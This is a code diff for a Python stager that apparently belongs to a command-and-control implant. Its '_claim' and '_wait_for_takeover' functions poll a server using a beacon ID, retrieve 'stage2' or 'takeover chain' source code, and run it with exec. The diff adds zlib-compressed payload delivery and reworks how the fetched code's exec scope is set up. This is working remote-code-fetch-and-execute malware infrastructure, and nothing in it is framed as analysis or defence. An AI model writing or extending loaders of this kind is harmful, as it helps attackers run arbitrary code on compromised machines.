@@ -102,6 +102,7 @@ def _claim(waiter_id="", attempt=0):
         "beacon_id": CONFIG["beacon_id"],
         "client_pub": _client_pub,
         "data": base64.b64encode(sealed).decode("ascii"),
+        "compact": True,
     }
     response = _transport_request(outer)
     if not isinstance(response, dict) or not response.get("data"):
@@ -110,21 +111,32 @@ def _claim(waiter_id="", attempt=0):
     return json.loads(raw_response.decode("utf-8"))
 
 
+def _response_source(response):
+    if not isinstance(response, dict):
+        return ""
+    source = response.get("source", "") or ""
+    packed = response.get("source_z", "") or ""
+    if packed:
+        source = zlib.decompress(base64.b64decode(packed)).decode("utf-8")
+    return source
+
+
 def _run_payload(source):
     try:
         _prefix = source.lstrip()[:40]
     except Exception:
         _prefix = ""
+    _takeover = _prefix.startswith("_wait_for_takeover(")
     # Server-generated takeover chain snippets need the bootstrap globals; the
     # actual stage2 payload gets an isolated globals dict so the Python 2
     # compatibility prelude is applied exactly once instead of recursively
     # patching its own wrappers in the bootstrap namespace.
-    if _prefix.startswith("_wait_for_takeover("):
-        _scope = globals()
-        _scope["__file__"] = "<onetime-payload>"
-        exec(compile(source, "<onetime-payload>", "exec"), _scope)
+    if _takeover:
+        scope = globals()
+        scope["__file__"] = "<onetime-payload>"
     else:
-        exec(compile(source, "<onetime-payload>", "exec"), {"__file__": "<onetime-payload>"})
+        scope = {"__file__": "<onetime-payload>"}
+    exec(compile(source, "<onetime-payload>", "exec"), scope, scope)
 
 
 def _wait_for_takeover(waiter_id, retries, interval):
@@ -136,7 +148,7 @@ def _wait_for_takeover(waiter_id, retries, interval):
             response = _claim(waiter_id=waiter_id, attempt=attempt)
         except Exception:
             continue
-        source = response.get("source") or ""
+        source = _response_source(response)
         if source:
             _run_payload(source)
             return
@@ -149,7 +161,7 @@ def main():
     except Exception as exc:
         print("one-time claim failed: " + str(exc), file=sys.stderr)
         raise SystemExit(1)
-    source = response.get("source") or ""
+    source = _response_source(response)
     if not source:
         raise SystemExit(1)
     _run_payload(source)
